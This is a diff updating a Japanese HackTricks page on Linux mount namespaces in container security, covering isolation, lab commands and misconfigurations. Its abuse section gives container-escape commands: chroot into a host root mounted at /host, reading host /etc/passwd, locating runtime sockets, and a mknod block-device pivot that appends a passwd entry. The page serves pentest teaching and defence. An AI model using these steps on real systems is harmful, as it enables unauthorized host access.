@@ -1,22 +1,23 @@
-# Mount Namespace
+# <span class="translation-source-anchor" id="mount-namespace"></span>マウント名前空間
 
 {{#include ../../../../../banners/hacktricks-training.md}}
 
-## 概要
+## <span class="translation-source-anchor" id="overview"></span>概要
 
-mount namespace は、プロセスから見える **mount table** を制御します。これは最も重要な container isolation 機能の1つです。root filesystem、bind mounts、tmpfs mounts、procfs view、sysfs exposure、そして多くの runtime-specific helper mounts は、すべてこの mount table を通じて表現されるためです。2つのプロセスがどちらも `/`、`/proc`、`/sys`、または `/tmp` にアクセスできる場合でも、それらのパスが何を指すかは、所属している mount namespace によって異なります。
+マウント名前空間は、プロセスから見える**マウントテーブル**を制御します。ルートファイルシステム、バインドマウント、tmpfsマウント、procfsのビュー、sysfsの公開、そしてランタイム固有のさまざまな補助マウントは、すべてこのマウントテーブルを通じて表現されるため、これはコンテナ分離における最も重要な機能の一つです。2つのプロセスがどちらも`/`、`/proc`、`/sys`、または`/tmp`にアクセスしていても、それらのパスが何を指すかは、属しているマウント名前空間によって異なります。
 
-container-security の観点では、mount namespace は「きちんと準備された application filesystem」である状態と、「このプロセスが host filesystem を直接見たり、影響を与えたりできる」状態の違いになることがよくあります。そのため、bind mounts、`hostPath` volumes、privileged mount operations、そして writable な `/proc` や `/sys` の exposures は、すべてこの namespace を中心に成り立っています。
+コンテナセキュリティの観点では、マウント名前空間があることで、「きちんと準備されたアプリケーション用ファイルシステム」と「このプロセスがホストのファイルシステムを直接見たり、影響を与えたりできる状態」との違いが生まれることがよくあります。そのため、バインドマウント、`hostPath`ボリューム、特権を伴うマウント操作、書き込み可能な`/proc`や`/sys`の公開は、すべてこの名前空間に関わっています。
 
-## Operation
+## <span class="translation-source-anchor" id="operation"></span>動作
 
-runtime が container を起動するとき、通常は新しい mount namespace を作成し、container 用の root filesystem を準備し、必要に応じて procfs やその他の helper filesystems を mount し、その後、必要に応じて bind mounts、tmpfs mounts、secrets、config maps、または host paths を追加します。その namespace 内でプロセスが実行されると、そのプロセスから見える mount の集合は、host のデフォルト view から大きく切り離されます。host は基盤となる実際の filesystem を引き続き認識できますが、container からは runtime によって組み立てられた filesystem が見えます。
+ランタイムがコンテナを起動すると、通常は新しいマウント名前空間を作成し、コンテナ用のルートファイルシステムを準備し、必要に応じてprocfsやその他の補助ファイルシステムをマウントしたうえで、バインドマウント、tmpfsマウント、シークレット、ConfigMap、またはホストパスを追加します。そのプロセスが名前空間内で実行されると、見えるマウントの集合は、ホストのデフォルトのビューからほぼ切り離されます。ホストには実際の基盤となるファイルシステムが引き続き見えますが、コンテナに見えるのはランタイムがコンテナ用に組み立てたものです。
 
-これは、host がすべてを管理し続けているにもかかわらず、container に独自の root filesystem があると思わせられるため強力です。一方で、runtime が誤った mount を公開すると、プロセスは host resources を突然可視化できるようになります。このようなアクセスから保護することを、security model の他の部分が想定していない可能性があります。
+この仕組みは、ホストがすべてを管理し続けているにもかかわらず、コンテナに独自のルートファイルシステムがあると思わせることができるため、強力です。一方で、ランタイムが誤ったマウントを公開すると、プロセスがホストのリソースを突然見られるようになり、それらのリソースがほかのセキュリティ対策によって保護される想定がなされていない場合もあるため、危険でもあります。
 
-## Lab
+## <span class="translation-source-anchor" id="lab"></span>実習
 
-次のコマンドで private mount namespace を作成できます。
+次のようにして、プライベートなマウント名前空間を作成できます。
+
 ```bash
 sudo unshare --mount --fork bash
 mount --make-rprivate /
@@ -24,65 +25,76 @@ mkdir -p /tmp/ns-lab
 mount -t tmpfs tmpfs /tmp/ns-lab
 mount | grep ns-lab
 ```
-その namespace の外側で別の shell を開き、mount table を確認すると、tmpfs mount は隔離された mount namespace 内にのみ存在することが分かります。これは、mount isolation が抽象的な理論ではなく、kernel がプロセスに対して文字どおり異なる mount table を提示していることを示す有用な演習です。
 
-その namespace の外側で別の shell を開き、mount table を確認すると、tmpfs mount は隔離された mount namespace 内にのみ存在します。
+この名前空間の外で別のシェルを開き、マウントテーブルを調べると、tmpfsマウントが分離されたマウント名前空間内にのみ存在することがわかります。これは、マウント分離が抽象的な理論ではなく、カーネルがプロセスに文字どおり別のマウントテーブルを提示していることを示す、有用な実習です。
+この名前空間の外で別のシェルを開き、マウントテーブルを調べると、tmpfsマウントは分離されたマウント名前空間内にのみ存在します。
 
-コンテナ内で簡単に比較すると、次のようになります：
+コンテナ内では、簡単に比較すると次のようになります。
+
 ```bash
 docker run --rm debian:stable-slim mount | head
 docker run --rm -v /:/host debian:stable-slim mount | grep /host
 ```
-2つ目の例は、runtime configurationによってファイルシステムの境界にいかに大きな穴が簡単に開いてしまうかを示しています。
 
-## Runtime Usage
+2つ目の例は、ランタイムの設定によってファイルシステムの境界に大きな穴を開けることが、いかに簡単かを示しています。
 
-Docker、Podman、containerd-based stacks、CRI-Oはすべて、通常のコンテナでprivate mount namespaceに依存しています。Kubernetesは、volumes、projected secrets、config maps、`hostPath` mountsに同じ仕組みを基盤として使用します。Incus/LXC environmentsもmount namespacesに大きく依存しています。特にsystem containersは、application containersよりもリッチでマシンに近いファイルシステムを公開することが多いためです。
+## <span class="translation-source-anchor" id="runtime-usage"></span>ランタイムでの利用
 
-つまり、コンテナのファイルシステム問題を調査するとき、通常見ているのはisolated Dockerのquirkではありません。ワークロードを起動したプラットフォームを通じて表面化した、mount-namespaceとruntime-configurationの問題です。
+Docker、Podman、containerdベースのスタック、CRI-Oは、いずれも通常のコンテナでプライベートなマウント名前空間に依存しています。Kubernetesも同じ仕組みを基盤として、ボリューム、投影されたシークレット、ConfigMap、`hostPath`マウントを実現しています。Incus/LXC環境もマウント名前空間に大きく依存しています。特に、システムコンテナはアプリケーションコンテナよりも、システム全体に近い豊富なファイルシステムを公開することが多いためです。
 
-## Misconfigurations
+つまり、コンテナのファイルシステムに関する問題を調査する際、通常はDocker固有の問題だけを見ているわけではありません。ワークロードを起動したプラットフォームを介して表面化した、マウント名前空間とランタイム設定の問題を調べているのです。
 
-最も明白で危険なミスは、bind mountを通じてhost root filesystemやその他の機密性の高いhost pathを公開することです。たとえば `-v /:/host` や、Kubernetesにおける書き込み可能な `hostPath` などです。この時点で問題は、もはや「コンテナから何らかの方法でescapeできるか」ではなく、「有用なhost contentのうち、どれだけがすでに直接見えており、書き込み可能なのか」になります。書き込み可能なhost bind mountがあると、exploitの残りの部分は、単純なfile placement、chroot、config modification、またはruntime socket discoveryで済むことがよくあります。
+## <span class="translation-source-anchor" id="misconfigurations"></span>設定ミス
 
-もう1つの一般的な問題は、より安全なcontainer viewを迂回する形でhost `/proc` や `/sys` を公開することです。これらのfilesystemsは通常のdata mountsではなく、kernelおよびprocess stateへのinterfaceです。ワークロードがhost versionsに直接到達できる場合、container hardeningの前提の多くが、もはやきれいには適用できなくなります。
+最も明白で危険なミスは、バインドマウントを通じてホストのルートファイルシステムやその他の機密性の高いホストパスを公開することです。たとえば、`-v /:/host`や、Kubernetesにおける書き込み可能な`hostPath`などです。この時点で、問題はもはや「コンテナは何とかして脱出できるか？」ではなく、「ホスト上の有用なデータのうち、どれだけがすでに直接見えていて、書き込み可能なのか？」です。書き込み可能なホストのバインドマウントがあれば、あとはファイルの配置、chrootの実行、設定の変更、ランタイムソケットの探索を行うだけで、エクスプロイトが成立することも少なくありません。
 
-read-only protectionsも重要です。read-only root filesystemによってコンテナが自動的にsecureになるわけではありませんが、attacker staging spaceを大幅に減らし、persistence、helper-binary placement、config tamperingをより困難にします。逆に、writable rootやwritable host bind mountがあると、攻撃者は次のstepを準備するための余地を得ます。
+もう一つよくある問題は、コンテナから見える安全なビューを迂回する形で、ホストの`/proc`や`/sys`を公開することです。これらのファイルシステムは通常のデータマウントではなく、カーネルやプロセスの状態にアクセスするためのインターフェースです。ワークロードがホスト側のものに直接アクセスできると、コンテナのハードニングを支える多くの前提が成り立たなくなります。
 
-## Abuse
+読み取り専用の保護も重要です。ルートファイルシステムを読み取り専用にしてもコンテナが自動的に安全になるわけではありませんが、攻撃者が作業に使える領域を大幅に減らし、永続化や補助バイナリの配置、設定の改ざんを難しくできます。反対に、書き込み可能なルートファイルシステムやホストのバインドマウントがあれば、攻撃者は次の手順に向けた準備を進められます。
 
-mount namespaceが誤って使用されている場合、攻撃者は一般的に4つの行動のいずれかを取ります。コンテナ外に残されるべきだった**host dataを読み取る**。writable bind mountsを通じて**host configurationを変更する**。capabilitiesとseccompが許可していれば、**追加のresourcesをmountまたはremountする**。または、コンテナplatform自体にさらなるaccessを要求できる、**強力なsocketsやruntime state directoriesに到達する**ことです。
+## <span class="translation-source-anchor" id="abuse"></span>悪用
 
-コンテナがすでにhost filesystemを見られる場合、security modelの残りの部分は直ちに変わります。
+マウント名前空間が不適切に使われている場合、攻撃者はよく次の4つのいずれかを行います。コンテナの外部にとどめておくべきホストデータを**読み取る**。書き込み可能なバインドマウントを通じて**ホストの設定を変更する**。ケイパビリティとseccompの設定が許せば、**追加のリソースをマウントまたは再マウントする**。あるいは、コンテナプラットフォーム自体にさらなるアクセスを要求できる、**強力なソケットやランタイムの状態ディレクトリにアクセスする**。
 
-host bind mountを疑った場合は、まず何が利用可能で、それが書き込み可能かどうかを確認します:
+コンテナからホストのファイルシステムがすでに見えている場合、セキュリティモデルはその時点で一変します。
+
+ホストのバインドマウントが疑われる場合は、まず何が利用可能で、書き込み可能かどうかを確認します。
+
 ```bash
 mount | grep -E ' /host| /mnt| /rootfs|bind'
 find /host -maxdepth 2 -ls 2>/dev/null | head -n 50
 touch /host/tmp/ht_test 2>/dev/null && echo "host write works"
 ```
-ホストの root ファイルシステムが read-write でマウントされている場合、ホストへの直接アクセスは、多くの場合、次のように簡単です:
+
+ホストのルートファイルシステムが読み書き可能な状態でマウントされている場合、ホストへの直接アクセスは多くの場合、次のように簡単です。
+
 ```bash
 ls -la /host
 cat /host/etc/passwd | head
 chroot /host /bin/bash 2>/dev/null || echo "chroot failed"
 ```
-直接 chroot するのではなく、privileged runtime access が目的なら、ソケットと runtime state を列挙する：
+
+直接chrootするのではなく、特権のあるランタイムアクセスを狙う場合は、ソケットとランタイムの状態を列挙します。
+
 ```bash
 find /host/run /host/var/run -maxdepth 2 -name '*.sock' 2>/dev/null
 find /host -maxdepth 4 \( -name docker.sock -o -name containerd.sock -o -name crio.sock \) 2>/dev/null
 ```
-`CAP_SYS_ADMIN` が存在する場合は、コンテナ内部から新しい mount を作成できるかどうかもテストします：
+
+`CAP_SYS_ADMIN`がある場合は、コンテナ内から新しいマウントを作成できるかどうかもテストします。
+
 ```bash
 mkdir -p /tmp/m
 mount -t tmpfs tmpfs /tmp/m 2>/dev/null && echo "tmpfs mount works"
 mount -o bind /host /tmp/m 2>/dev/null && echo "bind mount works"
 ```
-### 完全な例: Two-Shell `mknod` Pivot
 
-より専門的な abuse path は、container の root user が block device を作成でき、host と container が有用な形で user identity を共有しており、さらに attacker がすでに host 上で low-privilege foothold を得ている場合に現れます。この状況では、container は `/dev/sda` のような device node を作成でき、low-privilege host user は、対応する container process の `/proc/<pid>/root/` を通じて、後からそれを読み取ることができます。<sup>[[1]](#references)</sup>
+### <span class="translation-source-anchor" id="full-example-two-shell-mknod-pivot"></span>完全な例：2つのシェルを使った`mknod`による侵入
 
-container 内:
+コンテナのrootユーザーがブロックデバイスを作成でき、ホストとコンテナで有用な形でユーザーIDが共有されており、さらに攻撃者がホスト上で低権限の足がかりをすでに得ている場合、より特殊な悪用経路が存在します。この状況では、コンテナは`/dev/sda`のようなデバイスノードを作成でき、ホスト上の低権限ユーザーは後から`/proc/<pid>/root/`を介して、対応するコンテナプロセスのデバイスノードを読み取れます。<sup>[[1]](#references)</sup>
+
+コンテナ内:
+
 ```bash
 cd /
 mknod sda b 8 0
@@ -90,31 +102,36 @@ chmod 777 sda
 echo 'augustus:x:1000:1000:augustus:/home/augustus:/bin/bash' >> /etc/passwd
 /bin/sh
 ```
-ホストから、コンテナシェルの PID を特定した後、対応する低権限ユーザーとして:
+
+ホスト側で、コンテナシェルのPIDを特定した後、対応する低権限ユーザーとして:
+
 ```bash
 ps -auxf | grep /bin/sh
 grep -a 'HTB{' /proc/<pid>/root/sda
 ```
-重要な教訓は、正確な CTF string search そのものではありません。`/proc/<pid>/root/` を介した mount-namespace exposure により、cgroup device policy がコンテナ内部での直接使用を阻止していた場合でも、host user がコンテナによって作成された device nodes を再利用できる可能性があるという点です。<sup>[[1]](#references)</sup>
 
-## Checks
+重要なのは、CTFで使われる特定の文字列を検索することではありません。`/proc/<pid>/root/`を介してマウント名前空間が公開されると、cgroupのデバイスポリシーによってコンテナ内での直接利用が阻止されていても、ホストユーザーがコンテナで作成されたデバイスノードを再利用できる場合がある、という点です。<sup>[[1]](#references)</sup>
 
-これらのコマンドは、現在のプロセスが実際に存在している filesystem view を確認するためのものです。目的は、host-derived mounts、書き込み可能な sensitive paths、そして通常の application container root filesystem よりも広範に見えるものを見つけることです。
+## <span class="translation-source-anchor" id="checks"></span>確認項目
+
+これらのコマンドは、現在のプロセスが実際にどのようなファイルシステムを見ているかを確認するためのものです。ホスト由来のマウント、書き込み可能な機密パス、通常のアプリケーション用コンテナのルートファイルシステムよりも範囲が広そうなものを見つけるのが目的です。
+
 ```bash
 mount                               # Simple mount table overview
 findmnt                             # Structured mount tree with source and target
 cat /proc/self/mountinfo | head -n 40   # Kernel-level mount details
 ```
-ここで注目すべき点:
 
-- ホストからの Bind mount、特に `/`、`/proc`、`/sys`、runtime state ディレクトリ、または socket の場所は、すぐに目立つはずです。
-- 予期しない read-write mount は、通常、多数の read-only helper mount よりも重要です。
-- `mountinfo` は、パスが実際にホスト由来なのか、overlay-backed なのかを確認するのに適した場所です。
+注目すべき点：
 
-これらのチェックにより、**この namespace からどのリソースが見えるか**、**どのリソースがホスト由来か**、そして **どれが書き込み可能または security-sensitive か**を確認できます。
+- ホストからのバインドマウント、特に`/`、`/proc`、`/sys`、ランタイム状態ディレクトリ、ソケットの場所は、すぐに注目すべきです。
+- 予期しない読み書き可能なマウントは、通常、多数の読み取り専用ヘルパーマウントよりも重要です。
+- `mountinfo`は、あるパスが実際にホスト由来なのか、オーバーレイを基盤としているのかを確認するのに最適な場所であることがよくあります。
 
-## 参考文献
+これらの確認により、**この名前空間でどのリソースが見えるか**、**そのうちどれがホスト由来か**、そして**どれが書き込み可能、またはセキュリティ上重要か**がわかります。
 
-- [1] [When Containers Lie: Escaping Root and Breaking Docker Isolation](https://www.kayssel.com/post/docker-security-2/)
+## <span class="translation-source-anchor" id="references"></span>参考資料
+
+- [1] [コンテナが欺くとき：rootからの脱出とDockerの分離の破壊](https://www.kayssel.com/post/docker-security-2/)
 
 {{#include ../../../../../banners/hacktricks-training.md}}
